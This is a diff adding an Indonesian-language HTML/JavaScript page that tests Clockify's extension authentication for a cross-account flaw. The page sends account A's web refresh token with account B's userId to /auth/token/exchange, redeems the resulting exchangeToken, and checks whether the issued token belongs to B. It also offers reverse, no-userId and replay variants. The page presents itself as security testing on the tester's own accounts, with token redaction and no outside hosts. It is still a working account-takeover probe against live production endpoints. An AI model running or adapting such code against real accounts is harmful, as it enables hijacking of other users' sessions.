@@ -1,0 +1,205 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; connect-src https://global.api.clockify.me https://api.clockify.me">
+<title>yanlabs extension token-exchange check</title>
+<style>
+body{font-family:ui-monospace,Menlo,Consolas,monospace;background:#0a0e12;color:#e6edf3;margin:2rem auto;max-width:56rem;padding:0 1rem}
+label{display:block;margin:.8rem 0 .3rem;color:#9fb0c0}
+input{width:100%;box-sizing:border-box;padding:.6rem;background:#111820;color:#e6edf3;border:1px solid #233140;border-radius:.4rem}
+button{margin:.6rem .4rem .6rem 0;padding:.6rem 1rem;background:#12351f;color:#e6edf3;border:1px solid #3fb950;border-radius:.4rem;cursor:pointer}
+button.write{background:#3a2410;border-color:#d29922}
+button:disabled{opacity:.45;cursor:wait}
+pre{background:#111820;border:1px solid #233140;border-radius:.4rem;padding:1rem;white-space:pre-wrap;word-break:break-word;min-height:12rem}
+.note{color:#9fb0c0;line-height:1.6}
+</style>
+</head>
+<body>
+<h1>yanlabs extension token-exchange check</h1>
+<p class="note">Uji binding dua akun <b>milik sendiri</b>: web refresh token A + userId B ke <b>POST /auth/token/exchange</b>, lalu exchangeToken hasil ke <b>POST /auth/exchange</b>. Token hanya di memori halaman (tanpa localStorage/sessionStorage), tidak ditampilkan, dan teredaksi dari output. Bukan API key dan bukan extension refresh token: yang dipakai adalah <b>web refresh token</b> dari response redirect login extension akun sendiri. Urutan penentu: 0 parse lokal, 2 cross A&rarr;B, bila 2xx stop varian lain lalu 3 buktikan identitas token, 4 verifikasi /v1/user. Bila 2 ditolak, 1 baseline A membuktikan refresh A memang valid. CORS gagal = bukan negatif keamanan, ulangi manual Burp/Caido.</p>
+
+<label for="baseUrl">apiWriteEndpoint (dari /web/boot writeEndpoint; default environment source)</label>
+<input id="baseUrl" type="text" autocomplete="off" spellcheck="false" value="https://global.api.clockify.me">
+<label for="userIdA">userId A (owner, Clockify userId — bukan workspaceUserId CAKE)</label>
+<input id="userIdA" type="text" autocomplete="off" spellcheck="false" placeholder="sub access token A">
+<label for="refreshA">Web refresh token A</label>
+<input id="refreshA" type="password" autocomplete="off" spellcheck="false">
+<label for="userIdB">userId B (sentinel1)</label>
+<input id="userIdB" type="text" autocomplete="off" spellcheck="false" value="6b2543159ffa2979bf7f73de">
+<label for="refreshB">Web refresh token B (hanya untuk reverse B&rarr;A bila diperlukan)</label>
+<input id="refreshB" type="password" autocomplete="off" spellcheck="false">
+<div>
+<button id="btnDry">0. Dry-run + parse sub/exp lokal (tanpa request)</button>
+<button id="btnCross" class="write">2. POST token/exchange refreshA + userIdB (CROSS)</button>
+<button id="btnExchange" class="write">3. POST auth/exchange exchangeToken terakhir</button>
+<button id="btnVerify">4. GET /v1/user token hasil terakhir</button>
+<button id="btnBaseline" class="write">1. POST token/exchange refreshA + userIdA (baseline, sesudah cross ditolak)</button>
+<button id="btnReverse" class="write">5. POST token/exchange refreshB + userIdA (reverse)</button>
+<button id="btnNoUser" class="write">6. POST token/exchange refreshA tanpa userId</button>
+<button id="btnReplay" class="write">7. Replay exchangeToken terakhir ke auth/exchange</button>
+<button id="btnClear">Bersihkan output + token memori</button>
+</div>
+
+<pre id="out">Siap. Isi userIdA, refreshA, userIdB. Jalankan 0, lalu 2. Aman: cross ditolak 4xx dan baseline A lolos. Cross 2xx + token hasil sub=B = Critical account takeover, stop dan preserve bukti.</pre>
+
+<script>
+const out = document.getElementById("out");
+const buttons = [...document.querySelectorAll("button")];
+let lastExchangeToken = "";
+let lastExchangeLabel = "";
+let lastAccessToken = "";
+
+function val(id){ return document.getElementById(id).value.trim(); }
+function base(){ return val("baseUrl").replace(/\/+$/, ""); }
+function redact(text){
+  let s = String(text);
+  for (const secret of [val("refreshA"), val("refreshB"), lastExchangeToken, lastAccessToken]) {
+    if (secret) s = s.split(secret).join("[REDACTED]");
+  }
+  return s.replace(/"(exchangeToken|refreshToken|token|accessToken)"\s*:\s*"[^"]*"/g, '"$1":"[REDACTED]"');
+}
+function log(line){ out.textContent += "\n" + redact(line); }
+function setBusy(b){ buttons.forEach(x => x.disabled = b); }
+
+function jwtPayload(token){
+  try {
+    const part = token.split(".")[1];
+    if (!part) return null;
+    const b64 = part.replace(/-/g, "+").replace(/_/g, "/");
+    const padded = b64.padEnd(b64.length + ((4 - b64.length % 4) % 4), "=");
+    return JSON.parse(decodeURIComponent(escape(atob(padded))));
+  } catch (_) { return null; }
+}
+function describeJwt(label, token){
+  const p = jwtPayload(token);
+  if (!p) { log(label + ": bukan JWT terbaca lokal (sub/exp tidak tersedia)"); return null; }
+  const exp = p.exp ? new Date(p.exp * 1000).toISOString() : "-";
+  log(label + ": sub=" + (p.sub || "-") + " exp=" + exp + " expired=" + (p.exp ? (p.exp * 1000 <= Date.now()) : "-"));
+  return p;
+}
+function needFields(label, ids){
+  const missing = ids.filter(id => !val(id));
+  if (missing.length) { log(label + " -> field kosong: " + missing.join(", ")); return false; }
+  return true;
+}
+
+async function postJson(label, path, body){
+  setBusy(true);
+  log("\n" + label + " POST " + base() + path + " bodyKeys=" + Object.keys(body).join(",") +
+      (body.userId ? " userId=" + body.userId : " userId=(absent)"));
+  try {
+    const res = await fetch(base() + path, {
+      method: "POST",
+      headers: {
+        "Accept": "application/json",
+        "Content-Type": "application/json",
+        "App-Name": "extension-chrome",
+        "App-Version": "2.14.0"
+      },
+      body: JSON.stringify(body)
+    });
+    const text = await res.text();
+    log("HTTP " + res.status);
+    log((text.slice(0, 2000) || "(body kosong)"));
+    let json = null;
+    try { json = JSON.parse(text); } catch (_) {}
+    return {status: res.status, text, json};
+  } catch (e) {
+    log("ERROR " + e.message + " (CORS/jaringan; request mungkin tidak sampai — bukan negatif keamanan, pakai Burp/Caido manual)");
+    return null;
+  } finally { setBusy(false); }
+}
+
+async function tokenExchange(label, userId, refreshToken, includeUserId){
+  const body = includeUserId ? {userId, refreshToken} : {refreshToken};
+  const r = await postJson(label, "/auth/token/exchange", body);
+  if (r && r.status >= 200 && r.status < 300 && r.json && r.json.exchangeToken) {
+    lastExchangeToken = r.json.exchangeToken;
+    lastExchangeLabel = label;
+    log(">>> exchangeToken diterima dari " + label + " (disimpan memori saja). " +
+        (label.includes("CROSS") || label.includes("reverse") || label.includes("tanpa")
+          ? "STOP varian lain, jalankan 3 untuk membuktikan identitas token hasil."
+          : "Jalankan 3 untuk baseline identitas."));
+  } else if (r && r.status >= 200 && r.status < 300) {
+    log(">>> 2xx tanpa exchangeToken terbaca — preserve response, jangan lanjut varian.");
+  }
+  return r;
+}
+
+document.getElementById("btnDry").onclick = () => {
+  log("\n0 dry-run (tanpa request)");
+  log("POST " + base() + "/auth/token/exchange body={userId:userIdB, refreshToken:[REDACTED]}");
+  log("POST " + base() + "/auth/exchange body={exchangeToken:[REDACTED]}");
+  if (val("refreshA")) describeJwt("refreshA", val("refreshA"));
+  if (val("refreshB")) describeJwt("refreshB", val("refreshB"));
+  log("userIdA=" + (val("userIdA") || "(kosong)") + " userIdB=" + (val("userIdB") || "(kosong)"));
+};
+
+document.getElementById("btnCross").onclick = () => {
+  if (!needFields("2 cross", ["userIdB", "refreshA"])) return;
+  describeJwt("refreshA", val("refreshA"));
+  tokenExchange("2 CROSS refreshA+userIdB", val("userIdB"), val("refreshA"), true);
+};
+document.getElementById("btnBaseline").onclick = () => {
+  if (!needFields("1 baseline", ["userIdA", "refreshA"])) return;
+  tokenExchange("1 baseline refreshA+userIdA", val("userIdA"), val("refreshA"), true);
+};
+document.getElementById("btnReverse").onclick = () => {
+  if (!needFields("5 reverse", ["userIdA", "refreshB"])) return;
+  describeJwt("refreshB", val("refreshB"));
+  tokenExchange("5 reverse refreshB+userIdA", val("userIdA"), val("refreshB"), true);
+};
+document.getElementById("btnNoUser").onclick = () => {
+  if (!needFields("6 tanpa-userId", ["refreshA"])) return;
+  tokenExchange("6 tanpa userId refreshA", "", val("refreshA"), false);
+};
+
+async function doExchange(label){
+  if (!lastExchangeToken) { log(label + " -> exchangeToken memori kosong, jalankan 2/1/5/6 dulu."); return; }
+  const r = await postJson(label + " (" + lastExchangeLabel + ")", "/auth/exchange",
+    {exchangeToken: lastExchangeToken});
+  if (r && r.status >= 200 && r.status < 300 && r.json && r.json.token) {
+    lastAccessToken = r.json.token;
+    const p = describeJwt("token hasil", lastAccessToken);
+    if (p) {
+      if (p.sub === val("userIdB") && lastExchangeLabel.includes("CROSS"))
+        log(">>> CRITICAL: refresh A menghasilkan token B (sub=userIdB). Stop, preserve HTTP req/resp, verifikasi 4 sekali.");
+      else if (p.sub === val("userIdA") && lastExchangeLabel.includes("reverse"))
+        log(">>> CRITICAL: refresh B menghasilkan token A (sub=userIdA). Stop, preserve bukti, verifikasi 4 sekali.");
+      else log(">>> Token hasil sub=" + p.sub + " — bandingkan dengan pemilik refresh dan userId yang dikirim.");
+    }
+  }
+}
+document.getElementById("btnExchange").onclick = () => doExchange("3 auth/exchange");
+document.getElementById("btnReplay").onclick = () => doExchange("7 replay auth/exchange");
+
+document.getElementById("btnVerify").onclick = async () => {
+  if (!lastAccessToken) { log("4 verify -> token hasil memori kosong, jalankan 3 dulu."); return; }
+  setBusy(true);
+  log("\n4 verify GET https://api.clockify.me/api/v1/user X-Auth-Token=[REDACTED]");
+  try {
+    const res = await fetch("https://api.clockify.me/api/v1/user", {
+      headers: {"Accept": "application/json", "X-Auth-Token": lastAccessToken,
+                "App-Name": "extension-chrome", "App-Version": "2.14.0"}
+    });
+    const text = await res.text();
+    log("HTTP " + res.status);
+    try {
+      const j = JSON.parse(text);
+      log("identity id=" + (j.id || "-") + " status=" + (j.status || "-") +
+          " activeWorkspace=" + (j.activeWorkspace || "-"));
+    } catch (_) { log(text.slice(0, 1000) || "(body kosong)"); }
+  } catch (e) {
+    log("ERROR " + e.message + " (CORS/jaringan bukan negatif; identitas sub token tetap bukti utama)");
+  } finally { setBusy(false); }
+};
+
+document.getElementById("btnClear").onclick = () => {
+  lastExchangeToken = ""; lastExchangeLabel = ""; lastAccessToken = "";
+  out.textContent = "Output dan token memori dibersihkan.";
+};
+</script>
+</body>
+</html>
